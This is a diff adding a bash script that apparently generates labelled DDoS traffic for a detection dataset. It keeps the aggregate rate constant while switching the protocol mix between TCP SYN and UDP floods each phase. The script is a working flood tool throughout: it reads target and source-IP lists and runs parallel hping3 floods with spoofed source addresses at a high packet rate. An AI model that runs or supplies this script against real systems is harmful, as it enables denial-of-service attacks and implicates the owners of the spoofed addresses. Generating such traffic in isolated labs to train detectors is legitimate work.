@@ -1,0 +1,35 @@
+#!/bin/bash
+# DDoS label. Holds a constant aggregate rate while the protocol mix moves
+# between TCP SYN and UDP every phase. Rate and source spread stay flat, so
+# only proto_ratio changes.
+#
+# Usage: sudo ./proto_shift [targets_file] [source_ips_file] [duration_s] [phase_s]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-300}"
+PHASE="${4:-60}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t SOURCES < "$SOURCES_FILE"
+END=$((SECONDS + DURATION))
+MODES=("-S" "--udp")
+m=0
+
+while [[ $SECONDS -lt $END ]]; do
+    flag="${MODES[$((m % ${#MODES[@]}))]}"
+    PIDS=()
+    i=0
+    for src in "${SOURCES[@]}"; do
+        target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+        timeout "$PHASE" hping3 $flag -p "${target##*:}" -a "$src" -i u3000 \
+            "${target%%:*}" >/dev/null 2>&1 &
+        PIDS+=($!)
+        i=$((i + 1))
+    done
+    echo "proto_shift: phase $m, mode $flag"
+    wait "${PIDS[@]}" 2>/dev/null || true
+    m=$((m + 1))
+done
+echo "Done."
